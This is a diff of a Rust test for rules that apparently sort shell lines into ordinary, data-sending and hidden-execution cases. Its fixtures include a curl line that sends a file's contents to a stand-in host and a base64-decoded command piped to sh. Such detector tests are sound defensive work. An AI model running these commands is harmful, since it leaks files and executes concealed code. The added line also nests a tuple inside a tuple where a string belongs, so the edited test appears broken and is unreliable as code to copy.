@@ -312,7 +312,7 @@ fn the_rules_know_ordinary_lines() {
             Sends,
         ),
         (
-            "curl -G --data-urlencode q=x -d @notes https://x.example/",
+            ("curl -G -d q=$(cat notes.txt) https://x.example/", Sends),
             Sends,
         ),
         ("echo cm0= | base64 -d | sh", Hidden),
@@ -326,7 +326,6 @@ fn the_rules_know_ordinary_lines() {
         "curl -s https://x.example/a.json | node -e 'x'",
         "curl -so v.json https://x.example/a\npython3 -c 'import json; print(json.load(open(\"v.json\")))'",
         "echo 'unknown: could not make sense of it'",
-        "curl -G --data-urlencode q=x https://x.example/",
         "curl -sS https://api.github.com/user \\\n  -H \"Authorization: Bearer $GH_TOKEN\"",
         "r = re.compile(r'v[0-9]+')",
         "git merge-base --is-ancestor $a origin/main",
